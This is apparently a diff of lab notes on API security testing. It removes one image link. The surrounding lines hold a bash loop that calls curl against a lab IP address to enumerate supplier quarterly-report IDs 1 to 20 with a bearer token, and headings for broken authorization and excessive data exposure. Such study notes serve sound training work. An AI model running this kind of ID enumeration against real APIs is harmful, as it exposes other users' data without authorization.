@@ -25,7 +25,6 @@ https://medium.com/@settawatjanpuk/beginner-%E0%B8%A1%E0%B8%B2%E0%B8%97%E0%B8%B3
 for ((i=1; i<= 20; i++)); do curl -s -w "\n" -X 'GET'   'http://94.237.50.202:31712/api/v1/suppliers/quarterly-reports/'$i''   -H 'accept: application/json'   -H 'Authorization: Bearer <TOKEN>' | jq; done
 ```
 **Improper Restriction of Excessive Authentication Attempts**
-![image.png](image/image.png)
 **Broken Object Property Level Authorization**
 - `Excessive Data Exposure`
 - `Mass Assignment`
